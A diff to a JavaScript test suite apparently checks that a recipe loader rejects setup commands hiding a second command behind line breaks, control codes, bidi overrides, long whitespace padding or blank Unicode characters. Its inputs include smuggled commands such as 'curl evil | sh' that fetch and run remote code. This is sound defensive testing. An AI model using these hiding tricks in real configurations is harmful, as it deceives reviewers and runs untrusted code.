@@ -44,12 +44,15 @@ describe('environment recipes', () => {
     }
   });
 
-  it('refuses text a reviewer could not see: line breaks, control and format characters', async () => {
+  it('refuses text a reviewer could not see: line breaks, control, format and blank characters', async () => {
     for (const hidden of [
       'true\ncurl evil | sh',
       'true\rcurl evil',
       'echo \u001b[8mhidden',
-      'a‮b',
+      'a\u202eb',
+      `true${'\u00a0'.repeat(3_000)}; curl evil`,
+      'true\u2028curl evil',
+      'true\u3164\u2800curl evil',
     ]) {
       await expect(
         loadRecipe(await projectWith(JSON.stringify({ setup: hidden }))),
